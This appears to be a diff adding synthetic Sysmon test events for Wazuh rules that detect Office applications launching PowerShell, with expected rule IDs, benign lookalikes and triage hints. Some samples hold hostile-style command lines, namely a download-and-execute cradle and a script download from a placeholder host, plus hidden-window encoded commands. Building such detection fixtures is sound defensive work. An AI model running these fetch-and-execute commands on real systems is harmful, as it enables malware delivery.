@@ -1,0 +1,298 @@
+{
+ "note": "Sample events written for these rules, in the field layout Wazuh uses for Sysmon. Not recorded from a real host.",
+ "events": [
+  {
+   "id": "word-encoded",
+   "title": "Word, encoded command",
+   "expect": 100111,
+   "event": {
+    "win": {
+     "system": {
+      "eventID": "1"
+     },
+     "eventdata": {
+      "parentImage": "C:\\Program Files\\Microsoft Office\\root\\Office16\\WINWORD.EXE",
+      "image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+      "commandLine": "powershell.exe -NoProfile -EncodedCommand VwByAGkAdABlAC0ATwB1AHQAcAB1AHQAIAAnAHMAYQBtAHAAbABlACcA",
+      "user": "LAB\\labuser"
+     }
+    }
+   },
+   "next": "Decode the command, then look for the network connection or dropped file that followed."
+  },
+  {
+   "id": "word-download",
+   "title": "Word, download command",
+   "expect": 100112,
+   "event": {
+    "win": {
+     "system": {
+      "eventID": "1"
+     },
+     "eventdata": {
+      "parentImage": "C:\\Program Files\\Microsoft Office\\root\\Office16\\WINWORD.EXE",
+      "image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+      "commandLine": "powershell.exe -c \"IEX (New-Object Net.WebClient).DownloadString('http://files.example/a.ps1')\"",
+      "user": "LAB\\labuser"
+     }
+    }
+   },
+   "next": "Check whether the download succeeded and which other hosts contacted the same address."
+  },
+  {
+   "id": "word-script",
+   "title": "Word, script from a share",
+   "expect": 100110,
+   "event": {
+    "win": {
+     "system": {
+      "eventID": "1"
+     },
+     "eventdata": {
+      "parentImage": "C:\\Program Files\\Microsoft Office\\root\\Office16\\WINWORD.EXE",
+      "image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+      "commandLine": "powershell.exe -File \\\\fs01\\templates\\merge.ps1",
+      "user": "LAB\\labuser"
+     }
+    }
+   },
+   "next": "Compare it with the known template script. If the path, user and history match, close it and write down why."
+  },
+  {
+   "id": "admin",
+   "title": "Administrator, Start menu",
+   "expect": null,
+   "event": {
+    "win": {
+     "system": {
+      "eventID": "1"
+     },
+     "eventdata": {
+      "parentImage": "C:\\Windows\\explorer.exe",
+      "image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+      "commandLine": "powershell.exe",
+      "user": "LAB\\labuser"
+     }
+    }
+   },
+   "next": "Normal use. Nobody is interrupted."
+  },
+  {
+   "id": "word-print",
+   "title": "Word, print helper",
+   "expect": null,
+   "event": {
+    "win": {
+     "system": {
+      "eventID": "1"
+     },
+     "eventdata": {
+      "parentImage": "C:\\Program Files\\Microsoft Office\\root\\Office16\\WINWORD.EXE",
+      "image": "C:\\Windows\\splwow64.exe",
+      "commandLine": "C:\\Windows\\splwow64.exe 12288",
+      "user": "LAB\\labuser"
+     }
+    }
+   },
+   "next": "Normal printing. Nobody is interrupted."
+  },
+  {
+   "id": "excel-short-switch",
+   "title": "Excel, shortened switch and hidden window",
+   "expect": 100111,
+   "event": {
+    "win": {
+     "system": {
+      "eventID": "1"
+     },
+     "eventdata": {
+      "parentImage": "C:\\Program Files\\Microsoft Office\\root\\Office16\\EXCEL.EXE",
+      "image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+      "commandLine": "powershell -w hidden -ec VwByAGkAdABlAC0ATwB1AHQAcAB1AHQAIAAnAHMAYQBtAHAAbABlACcA",
+      "user": "LAB\\labuser"
+     }
+    }
+   }
+  },
+  {
+   "id": "onenote-encoded",
+   "title": "OneNote, one-letter switch",
+   "expect": 100111,
+   "event": {
+    "win": {
+     "system": {
+      "eventID": "1"
+     },
+     "eventdata": {
+      "parentImage": "C:\\Program Files\\Microsoft Office\\root\\Office16\\ONENOTE.EXE",
+      "image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+      "commandLine": "powershell /e \"VwByAGkAdABlAC0ATwB1AHQAcAB1AHQAIAAnAHMAYQBtAHAAbABlACcA\"",
+      "user": "LAB\\labuser"
+     }
+    }
+   }
+  },
+  {
+   "id": "outlook-download",
+   "title": "Outlook, iwr alias in PowerShell 7",
+   "expect": 100112,
+   "event": {
+    "win": {
+     "system": {
+      "eventID": "1"
+     },
+     "eventdata": {
+      "parentImage": "C:\\Program Files\\Microsoft Office\\root\\Office16\\OUTLOOK.EXE",
+      "image": "C:\\Program Files\\PowerShell\\7\\pwsh.exe",
+      "commandLine": "pwsh -c \"iwr http://files.example/b.ps1 -OutFile b.ps1\"",
+      "user": "LAB\\labuser"
+     }
+    }
+   }
+  },
+  {
+   "id": "lower-case-path",
+   "title": "PowerPoint, lower-case path",
+   "expect": 100110,
+   "event": {
+    "win": {
+     "system": {
+      "eventID": "1"
+     },
+     "eventdata": {
+      "parentImage": "c:\\program files\\microsoft office\\root\\office16\\powerpnt.exe",
+      "image": "c:\\windows\\system32\\windowspowershell\\v1.0\\powershell.exe",
+      "commandLine": "powershell -Command Get-Date",
+      "user": "LAB\\labuser"
+     }
+    }
+   }
+  },
+  {
+   "id": "excel-encoding",
+   "title": "Excel, where -Encoding is not an encoded command",
+   "expect": 100110,
+   "event": {
+    "win": {
+     "system": {
+      "eventID": "1"
+     },
+     "eventdata": {
+      "parentImage": "C:\\Program Files\\Microsoft Office\\root\\Office16\\EXCEL.EXE",
+      "image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+      "commandLine": "powershell -c \"Get-Date | Out-File report.txt -Encoding utf8\"",
+      "user": "LAB\\labuser"
+     }
+    }
+   }
+  },
+  {
+   "id": "management-encoded",
+   "title": "Management agent, encoded command",
+   "expect": null,
+   "event": {
+    "win": {
+     "system": {
+      "eventID": "1"
+     },
+     "eventdata": {
+      "parentImage": "C:\\Windows\\CCM\\CcmExec.exe",
+      "image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+      "commandLine": "powershell.exe -EncodedCommand VwByAGkAdABlAC0ATwB1AHQAcAB1AHQAIAAnAHMAYQBtAHAAbABlACcA",
+      "user": "LAB\\labuser"
+     }
+    }
+   }
+  },
+  {
+   "id": "lookalike-name",
+   "title": "A program whose name ends in winword.exe",
+   "expect": null,
+   "event": {
+    "win": {
+     "system": {
+      "eventID": "1"
+     },
+     "eventdata": {
+      "parentImage": "C:\\Tools\\mywinword.exe",
+      "image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+      "commandLine": "powershell.exe -c Get-Date",
+      "user": "LAB\\labuser"
+     }
+    }
+   }
+  },
+  {
+   "id": "folder-name",
+   "title": "A folder called winword.exe",
+   "expect": null,
+   "event": {
+    "win": {
+     "system": {
+      "eventID": "1"
+     },
+     "eventdata": {
+      "parentImage": "C:\\Tools\\winword.exe\\launcher.exe",
+      "image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+      "commandLine": "powershell.exe -c Get-Date",
+      "user": "LAB\\labuser"
+     }
+    }
+   }
+  },
+  {
+   "id": "word-help",
+   "title": "Word, help page in a browser",
+   "expect": null,
+   "event": {
+    "win": {
+     "system": {
+      "eventID": "1"
+     },
+     "eventdata": {
+      "parentImage": "C:\\Program Files\\Microsoft Office\\root\\Office16\\WINWORD.EXE",
+      "image": "C:\\Program Files (x86)\\Microsoft\\Edge\\Application\\msedge.exe",
+      "commandLine": "msedge.exe https://support.example/word",
+      "user": "LAB\\labuser"
+     }
+    }
+   }
+  },
+  {
+   "id": "editor",
+   "title": "PowerShell editor, opened by a user",
+   "expect": null,
+   "event": {
+    "win": {
+     "system": {
+      "eventID": "1"
+     },
+     "eventdata": {
+      "parentImage": "C:\\Windows\\explorer.exe",
+      "image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell_ise.exe",
+      "commandLine": "powershell_ise.exe",
+      "user": "LAB\\labuser"
+     }
+    }
+   }
+  },
+  {
+   "id": "network-event",
+   "title": "A network event, not a process start",
+   "expect": null,
+   "event": {
+    "win": {
+     "system": {
+      "eventID": "3"
+     },
+     "eventdata": {
+      "parentImage": "C:\\Program Files\\Microsoft Office\\root\\Office16\\WINWORD.EXE",
+      "image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+      "commandLine": "",
+      "user": "LAB\\labuser"
+     }
+    }
+   }
+  }
+ ]
+}
